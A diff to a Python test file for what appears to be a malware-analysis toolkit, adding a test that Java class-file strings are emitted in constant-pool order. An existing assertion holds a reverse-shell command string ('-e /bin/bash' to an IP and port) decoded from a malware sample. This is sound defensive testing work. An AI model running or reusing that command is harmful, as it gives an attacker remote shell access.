@@ -1,6 +1,8 @@
 import lzma
 import base64
 
+from refinery.lib.java import JvClassFile, JvConstType, JvString
+
 from ... import TestUnitBase
 
 
@@ -61,3 +63,12 @@ class TestJavaStrings(TestUnitBase):
             '49{3K00FiH#0UTYoT_>avBYQl0ssI200dcD'
         ))
         self.assertEqual(str(data | unit).strip(), '/dev/shm/n -e /bin/bash 194.165.16''.24 8227')
+
+    def test_strings_are_emitted_in_constant_pool_order(self):
+        data = self.download_sample('31055a528f9a139104a0ce8f4da6b4b89a37a800715292ae7f8f190b2a7b6582')
+        expected = [
+            entry.value for entry in JvClassFile.Parse(data).pool
+            if isinstance(entry, JvString) and entry.tag == JvConstType.String
+        ]
+        self.assertGreater(len(expected), 10)
+        self.assertListEqual(data | self.load() | [str], expected)
